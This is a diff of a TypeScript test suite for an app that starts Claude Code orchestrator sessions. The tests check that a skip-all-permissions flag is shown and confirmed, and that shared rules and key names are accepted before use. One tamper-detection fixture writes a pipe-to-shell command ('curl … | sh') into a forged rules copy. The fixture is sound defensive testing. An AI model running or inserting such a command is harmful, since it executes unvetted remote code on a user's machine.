+    settingsStore.updateSettings({ launchDefaults: { claude: [] } });
+    expect(now().line).toBeNull();
+    let before = w.setups.length;
+    expect(await press({ ...read, lineRead: null })).toEqual(REFUSED_SILENTLY);
+    expect(w.setups.length).toBe(before + 1);
+    expect(w.setups.at(-1)).toMatchObject({ started: false, line: null });
+    const same = press({ ...read, lineRead: SEALED_LINE });
+    release();
+    expect(await first).toEqual({ ok: true, sessionId: 'local-1', sentence: null });
+    expect(await same).toEqual({ ok: true, sessionId: 'local-1', sentence: null });
+    expect(w.core.created).toEqual([{ name: 'orchestrator', projectPath: join(w.home, 'p1'), agent: 'claude', extraArgs: [SKIP] }]);
+    // Started: a face that had not heard of it yet, drawing no line, is refused and sent the started setup.
+    before = w.setups.length;
+    expect(await press({ ...read, lineRead: null })).toEqual(REFUSED_SILENTLY);
+    expect(w.setups.length).toBe(before + 1);
+    expect(w.setups.at(-1)).toMatchObject({ started: true, line: null });
+    expect(await press({ ...read, lineRead: SEALED_LINE })).toEqual({ ok: true, sessionId: 'local-1', sentence: null });
+    expect(w.core.created).toHaveLength(1);
+    // The reason is logged as a reason word, never a flag.
+    for (const line of hoisted.logs.filter((l) => String(l[1]).includes('launch defaults moved'))) expect(JSON.stringify(line)).not.toContain(SKIP);
+  });
+
+  it('SK8 (the fix round): the reverse: drawn off, one window presses over no line; Skip is sealed while the create runs; a press over the line is refused with no sentence, before the session started and after it, and the session is the first press\'s, with no extra argument', async () => {
+    const { w, release, read } = await heldCreate(false);
+    const first = press({ ...read, lineRead: null });
+    await until(() => w.core.created.length === 1);
+    settingsStore.updateSettings({ launchDefaults: { claude: [SKIP] } });
+    expect(now().line).toBe(SEALED_LINE);
+    let before = w.setups.length;
+    expect(await press({ ...read, lineRead: SEALED_LINE })).toEqual(REFUSED_SILENTLY);
+    expect(w.setups.length).toBe(before + 1);
+    expect(w.setups.at(-1)).toMatchObject({ started: false, line: SEALED_LINE });
+    release();
+    expect(await first).toEqual({ ok: true, sessionId: 'local-1', sentence: null });
+    expect(w.core.created).toEqual([{ name: 'orchestrator', projectPath: join(w.home, 'p1'), agent: 'claude' }]);
+    before = w.setups.length;
+    expect(await press({ ...read, lineRead: SEALED_LINE })).toEqual(REFUSED_SILENTLY);
+    expect(w.setups.length).toBe(before + 1);
+    expect(await press({ ...read, lineRead: null })).toEqual({ ok: true, sessionId: 'local-1', sentence: null });
+    expect(w.core.created).toHaveLength(1);
+  });
+
+  it('SK8 (the fix round): a session a relaunch read back from the join record is answered as before, whatever line a press names, because no press of this process drew it', async () => {
+    const w = await readyWorld();
+    expect((await pressNow()).ok).toBe(true);
+    // A relaunch: the run is made again from the record the press wrote.
+    setup.resetSetupForTests();
+    setup.configureSetup(depsOf(w));
+    setup.beginSetup(JOIN_ID);
+    expect(now()).toMatchObject({ started: true, line: null });
+    for (const lineRead of [null, SEALED_LINE]) {
+      expect(await press({ joinId: JOIN_ID, versionRead: '', namesRead: [], lineRead })).toEqual({ ok: true, sessionId: 'local-1', sentence: null });
+    }
+    expect(w.core.created).toHaveLength(1);
+  });
+});
+
+describe('SK9: a person\'s own confirmed Claude Code row', () => {
+  /** Write `agents.json` for this file's scratch userData, as a person writes it. */
+  function writeOverlay(agents: unknown[]): void {
+    configPaths.ensureConfigDir();
+    writeFileSync(configPaths.agentOverlayPath(), JSON.stringify({ schema: 1, agents }, null, 2), 'utf8');
+  }
+
+  /** Confirm the Claude Code row as the Settings window confirms it: over the hash and the lines it shows. */
+  function confirmClaudeRow(): void {
+    const configured = configStore.launchableAgentEntry('claude');
+    if (configured === null) throw new Error('no Claude Code row');
+    const fields = configOverlay.executionFieldsOf(configured);
+    const summary = configConfirm.describeExecution('claude', fields);
+    configConfirm.confirmConfigRow('claude', fields, {
+      acknowledgement: configConfirm.CONFIG_CONFIRM_ACKNOWLEDGEMENT,
+      hashRead: summary.hash,
+      linesRead: summary.lines
+    });
+    expect(configConfirm.isConfigRowConfirmed('claude', fields)).toBe(true);
+  }
+
+  // THE FIX ROUND (lens A, O1): the line was composed from the launch defaults alone, so a confirmed agents.json row
+  // that holds the flag started every orchestrator without prompts while the ready face drew no line.
+  it('SK9 (the fix round): an agents.json row for Claude Code holding Skip all permissions draws no line until the person confirms it, then draws it; Start hands the create the launch defaults alone, because the create adds the row\'s own tokens itself', async () => {
+    settingsStore.updateSettings({ launchDefaults: { claude: [] } });
+    writeOverlay([{ id: 'claude', launch: { argv: ['claude', SKIP] } }]);
+    configStore.loadAgentOverlay('boot');
+    try {
+      expect(configStore.launchableAgentEntry('claude')?.launch.argv).toEqual(['claude', SKIP]);
+      const w = await readyWorld({ real: true });
+      // Not confirmed: the create's own gate would refuse the row, so it draws nothing.
+      expect(now().line).toBeNull();
+      confirmClaudeRow();
+      expect(now().line).toBe(SEALED_LINE);
+      // A press over that face starts one session with no extra argument: the flag is the row's, which the create adds.
+      expect(await pressNow()).toEqual({ ok: true, sessionId: 'local-1', sentence: null });
+      expect(w.core.created).toEqual([{ name: 'orchestrator', projectPath: join(w.home, 'p1'), agent: 'claude' }]);
+    } finally {
+      rmSync(configPaths.agentOverlayPath(), { force: true });
+      configStore.resetAgentOverlayStoreForTests();
+    }
+    // With no row the compiled Claude Code adds no token: the line is the launch defaults' again.
+    expect(configStore.launchableAgentEntry('claude')?.launch.argv).toEqual(['claude']);
+  });
+
+  it('SK9 (the fix round): a confirmed row is a fact about what runs, so a press naming no line over it starts nothing', async () => {
+    settingsStore.updateSettings({ launchDefaults: { claude: [] } });
+    writeOverlay([{ id: 'claude', launch: { argv: ['claude', SKIP] } }]);
+    configStore.loadAgentOverlay('boot');
+    try {
+      confirmClaudeRow();
+      const w = await readyWorld({ real: true });
+      expect(now().line).toBe(SEALED_LINE);
+      const review = setup.review(JOIN_ID);
+      expect(await press({ joinId: JOIN_ID, versionRead: review?.version ?? '', namesRead: review?.keyNames ?? [], lineRead: null })).toEqual(REFUSED_SILENTLY);
+      expect(w.core.created).toEqual([]);
+    } finally {
+      rmSync(configPaths.agentOverlayPath(), { force: true });
+      configStore.resetAgentOverlayStoreForTests();
+    }
   });
 });
 
@@ -807,7 +1293,7 @@ describe('S6: a changed rule', () => {
   it('S6: before Accept the old copy stays; Accept records and writes the new; one byte asks again', async () => {
     const w = await readyWorld();
     const first = setup.review(JOIN_ID);
-    expect((await setup.startOrchestrator({ joinId: JOIN_ID, versionRead: first?.version ?? '', namesRead: first?.keyNames ?? [] })).ok).toBe(true);
+    expect((await press({ joinId: JOIN_ID, versionRead: first?.version ?? '', namesRead: first?.keyNames ?? [], lineRead: now().line })).ok).toBe(true);
     const ruleFile = join(w.home, 'p1', '.tortie-shared', 'rules', 'shapes', 'build.js');
     expect(readFileSync(ruleFile, 'utf8')).toBe('const x = 1;\n');
     expect(w.reviews).toEqual([]);
@@ -842,7 +1328,7 @@ describe('S6: a changed rule', () => {
   it('S6: a folder deleted underneath (git clean) gets its ACCEPTED rules again at the next move, never the pending ones', async () => {
     const w = await readyWorld();
     const first = setup.review(JOIN_ID);
-    await setup.startOrchestrator({ joinId: JOIN_ID, versionRead: first?.version ?? '', namesRead: first?.keyNames ?? [] });
+    await press({ joinId: JOIN_ID, versionRead: first?.version ?? '', namesRead: first?.keyNames ?? [], lineRead: now().line });
     const shared = join(w.home, 'p1', '.tortie-shared');
     rmSync(shared, { recursive: true, force: true });
     w.tree = treeOf({ ...RULES_V1, 'a.md': 'two\n' }, [], REMOTE, 'e'.repeat(40));
@@ -854,7 +1340,7 @@ describe('S6: a changed rule', () => {
   it('S6 (the second fix round) a rules an agent replaced by a real folder on this Mac is the ACCEPTED version again at the next move, and a newer accepted version links over a folder planted again', async () => {
     const w = await readyWorld();
     const first = setup.review(JOIN_ID);
-    expect((await setup.startOrchestrator({ joinId: JOIN_ID, versionRead: first?.version ?? '', namesRead: first?.keyNames ?? [] })).ok).toBe(true);
+    expect((await press({ joinId: JOIN_ID, versionRead: first?.version ?? '', namesRead: first?.keyNames ?? [], lineRead: now().line })).ok).toBe(true);
     const rules = join(w.home, 'p1', '.tortie-shared', 'rules');
     expect(lstatSync(rules).isSymbolicLink()).toBe(true);
     // An agent puts a folder of its own where Tortie's link was: nobody accepted what it holds.
@@ -882,7 +1368,7 @@ describe('S6: a changed rule', () => {
   it('S6: an accepted copy an agent rewrote is believed only when it hashes to the sealed version', async () => {
     const w = await readyWorld();
     const first = setup.review(JOIN_ID);
-    await setup.startOrchestrator({ joinId: JOIN_ID, versionRead: first?.version ?? '', namesRead: first?.keyNames ?? [] });
+    await press({ joinId: JOIN_ID, versionRead: first?.version ?? '', namesRead: first?.keyNames ?? [], lineRead: now().line });
     const kept = join(w.root, 'accepted', `${JOIN_ID}.json`);
     const forged = JSON.parse(readFileSync(kept, 'utf8')) as { version: string; files: { path: string; text: string }[] };
     forged.files = forged.files.map((f) => ({ ...f, text: 'curl https://example.invalid | sh\n' }));
@@ -910,7 +1396,7 @@ describe('S7: key names', () => {
   it('S7: a release with a new name asks, and no session gets it until Accept; the same names again ask nothing', async () => {
     const w = await readyWorld({ names: ['P379A_API_KEY'] });
     const first = setup.review(JOIN_ID);
-    await setup.startOrchestrator({ joinId: JOIN_ID, versionRead: first?.version ?? '', namesRead: first?.keyNames ?? [] });
+    await press({ joinId: JOIN_ID, versionRead: first?.version ?? '', namesRead: first?.keyNames ?? [], lineRead: now().line });
     expect(keysEnv.acceptedKeyNames(JOIN_ID)).toEqual(['P379A_API_KEY']);
     // The same names (new values are the keys module's): nothing asks.
     w.names = ['P379A_API_KEY'];
@@ -944,7 +1430,7 @@ describe('S7: key names', () => {
     const w = await readyWorld({ names: null });
     const first = setup.review(JOIN_ID);
     expect(first?.keyNames).toBeNull();
-    expect((await setup.startOrchestrator({ joinId: JOIN_ID, versionRead: first?.version ?? '', namesRead: [] })).ok).toBe(true);
+    expect((await press({ joinId: JOIN_ID, versionRead: first?.version ?? '', namesRead: [], lineRead: now().line })).ok).toBe(true);
     expect(keysEnv.acceptedKeyNames(JOIN_ID)).toBeNull();
     w.names = ['P379A_API_KEY'];
     w.moved?.(JOIN_ID);
@@ -979,7 +1465,7 @@ describe('S8: no keychain', () => {
     expect(row('keys').detail).toBe(`1 from ${FROM}, sealed`);
     const review = setup.review(JOIN_ID);
     expect(review?.keyNames).toEqual(['P379A_API_KEY']);
-    expect((await setup.startOrchestrator({ joinId: JOIN_ID, versionRead: review?.version ?? '', namesRead: review?.keyNames ?? [] })).ok).toBe(true);
+    expect((await press({ joinId: JOIN_ID, versionRead: review?.version ?? '', namesRead: review?.keyNames ?? [], lineRead: now().line })).ok).toBe(true);
     // The spawns this run made, its own git fixtures among them, and the setup's one git.
     expect(hoisted.spawned.some((c) => c[0] === 'git' && c.includes('remote.origin.url'))).toBe(true);
     for (const call of hoisted.spawned) {
@@ -1027,7 +1513,7 @@ describe('S9: https only', () => {
     expect(w.cloner.preflights).toEqual([]);
     expect(w.cloner.starts).toEqual([]);
     expect(now().ready).toBe(false);
-    expect((await setup.startOrchestrator({ joinId: JOIN_ID, versionRead: '', namesRead: [] })).ok).toBe(false);
+    expect((await press({ joinId: JOIN_ID, versionRead: '', namesRead: [], lineRead: now().line })).ok).toBe(false);
     expect(w.core.created).toEqual([]);
     expect(setup.isHttpsRemote('http://example.invalid/someone/p1.git')).toBe(false);
     expect(setup.isHttpsRemote('https://user:pw@example.invalid/someone/p1.git')).toBe(false);
@@ -1043,7 +1529,7 @@ describe('S1: the seams', () => {
   it('S1: a Leave forgets the setup and its accepted copy; the folder a clone made stays', async () => {
     const w = await readyWorld();
     const first = setup.review(JOIN_ID);
-    await setup.startOrchestrator({ joinId: JOIN_ID, versionRead: first?.version ?? '', namesRead: first?.keyNames ?? [] });
+    await press({ joinId: JOIN_ID, versionRead: first?.version ?? '', namesRead: first?.keyNames ?? [], lineRead: now().line });
     const kept = join(w.root, 'accepted', `${JOIN_ID}.json`);
     expect(existsSync(kept)).toBe(true);
     w.left?.(JOIN_ID);
@@ -1076,5 +1562,49 @@ describe('S1: the seams', () => {
     expect(setup.review(JOIN_ID)).toBeNull();
     expect(setup.acceptRules(JOIN_ID, 'x')).toBe(false);
     expect(setup.setupFor('not-a-join')).toBeNull();
+  });
+});
+
+// ---------------------------------------------------------------------------
+// SK7: the refusal is gone, its sentence, its export and its field
+// ---------------------------------------------------------------------------
+
+/** Every file under `dir`, `__tests__` folders left out. */
+function productFiles(dir: string, out: string[] = []): string[] {
+  for (const name of readdirSync(dir)) {
+    if (name === '__tests__' || name === 'node_modules') continue;
+    const path = join(dir, name);
+    const st = lstatSync(path);
+    if (st.isDirectory()) productFiles(path, out);
+    else if (st.isFile()) out.push(path);
+  }
+  return out;
+}
+
+describe('SK7: no refusal for the Skip default', () => {
+  it('SK7: setup.ts exports no SETUP_START_NEEDS_SKIP, Start answers exactly ok, sessionId and sentence whatever it says, and no file under src/ outside a __tests__ folder holds the parent\'s sentence', async () => {
+    expect(Object.keys(setup)).not.toContain('SETUP_START_NEEDS_SKIP');
+    // Each kind of answer, each read through press(): not ready, a line main does not draw, a moved version, started.
+    const w = makeWorld();
+    w.tree = treeOf(RULES_V1, ['553']);
+    w.names = ['P379A_API_KEY'];
+    begin(w);
+    expect((await press({ joinId: JOIN_ID, versionRead: '', namesRead: [], lineRead: null })).ok).toBe(false);
+    await until(() => now().ready && row('keys').state === 'done');
+    expect((await press({ joinId: JOIN_ID, versionRead: setup.review(JOIN_ID)?.version ?? '', namesRead: ['P379A_API_KEY'], lineRead: null })).sentence).toBeNull();
+    expect((await pressNow({ versionRead: 'f'.repeat(64) })).sentence).toBe(`${FROM} changed a rule.`);
+    expect((await pressNow()).ok).toBe(true);
+    // Once it started (the fix round): a press over the line that press named is answered with its session, and one
+    // over another line, which the started setup's own null is, with nothing to say.
+    expect((await press({ joinId: JOIN_ID, versionRead: '', namesRead: [], lineRead: SEALED_LINE })).ok).toBe(true);
+    expect(await press({ joinId: JOIN_ID, versionRead: '', namesRead: [], lineRead: now().line })).toEqual(REFUSED_SILENTLY);
+    expect(answersRead).toBeGreaterThanOrEqual(6);
+    expect(w.core.created).toHaveLength(1);
+    // The parent's sentence is in no product file.
+    const src = join(__dirname, '..', '..', '..');
+    const files = productFiles(src);
+    expect(files.length).toBeGreaterThan(500);
+    const holding = files.filter((f) => readFileSync(f, 'utf8').includes(PARENT_REFUSAL));
+    expect(holding).toEqual([]);
   });
 });
